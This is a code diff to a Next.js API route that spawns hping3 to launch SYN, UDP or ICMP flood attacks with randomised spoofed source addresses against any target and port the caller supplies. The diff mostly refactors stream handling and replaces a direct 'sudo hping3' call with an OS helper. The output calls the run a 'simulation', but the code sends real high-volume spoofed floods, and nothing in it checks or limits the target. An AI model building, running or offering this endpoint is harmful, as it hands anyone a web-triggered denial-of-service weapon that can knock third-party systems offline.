@@ -1,5 +1,6 @@
 import { NextResponse } from 'next/server';
 import { spawn } from 'child_process';
+import { getCommand } from '@/lib/os-utils';
 
 export async function POST(req: Request) {
   try {
@@ -13,52 +14,75 @@ export async function POST(req: Request) {
     
     const stream = new ReadableStream({
       async start(controller) {
+        let isActive = true;
+
+        const safeEnqueue = (msg: string) => {
+          if (isActive) {
+            try {
+              controller.enqueue(encoder.encode(msg));
+            } catch (e) {
+              isActive = false;
+            }
+          }
+        };
+
+        const safeClose = () => {
+          if (isActive) {
+            isActive = false;
+            try {
+              controller.close();
+            } catch (e) {}
+          }
+        };
+
         try {
           // hping3 -S --flood --rand-source -p <port> <target>
           // Note: This is an EXTREMELY high-volume tool.
-          let args = ['-S', '--flood', '--rand-source', target];
+          let hpingArgs = ['-S', '--flood', '--rand-source', target];
           
           if (port) {
-            args.push('-p', port);
+            hpingArgs.push('-p', port);
           }
 
           if (mode === 'udp') {
-            args = ['--udp', '--flood', '--rand-source', target];
+            hpingArgs = ['--udp', '--flood', '--rand-source', target];
           } else if (mode === 'icmp') {
-            args = ['--icmp', '--flood', '--rand-source', target];
+            hpingArgs = ['--icmp', '--flood', '--rand-source', target];
           }
           
-          const proc = spawn('sudo', ['hping3', ...args]);
+          const { cmd, args } = getCommand('hping3', hpingArgs);
+          const proc = spawn(cmd, args);
           
-          controller.enqueue(encoder.encode(`[ATTACK] Initializing ${mode?.toUpperCase() || 'SYN'} Flood simulation...\n`));
-          controller.enqueue(encoder.encode(`[ATTACK] Target: ${target}${port ? `:${port}` : ''}\n`));
-          controller.enqueue(encoder.encode(`[ATTACK] Mode: Flood (+Random Source IP)\n\n`));
+          safeEnqueue(`[ATTACK] Initializing ${mode?.toUpperCase() || 'SYN'} Flood simulation...\n`);
+          safeEnqueue(`[ATTACK] Target: ${target}${port ? `:${port}` : ''}\n`);
+          safeEnqueue(`[ATTACK] Mode: Flood (+Random Source IP)\n\n`);
 
           proc.stdout.on('data', (data) => {
-            controller.enqueue(encoder.encode(data.toString()));
+            safeEnqueue(data.toString());
           });
 
           proc.stderr.on('data', (data) => {
-            controller.enqueue(encoder.encode(data.toString()));
+            safeEnqueue(data.toString());
           });
 
           proc.on('close', (code) => {
-            controller.enqueue(encoder.encode(`\n[ATTACK] Simulation stopped (Code: ${code})\n`));
-            controller.close();
+            safeEnqueue(`\n[ATTACK] Simulation stopped (Code: ${code})\n`);
+            safeClose();
           });
           
           proc.on('error', (err) => {
-            controller.enqueue(encoder.encode(`\nError starting attack: ${err.message}. Is hping3 installed?\n`));
-            controller.close();
+            safeEnqueue(`\nError starting attack: ${err.message}. Is hping3 installed?\n`);
+            safeClose();
           });
 
           return () => {
             if (proc) proc.kill('SIGTERM');
+            safeClose();
           };
 
         } catch (err: any) {
-          controller.enqueue(encoder.encode(`Fatal Error: ${err.message}`));
-          controller.close();
+          safeEnqueue(`Fatal Error: ${err.message}`);
+          safeClose();
         }
       }
     });
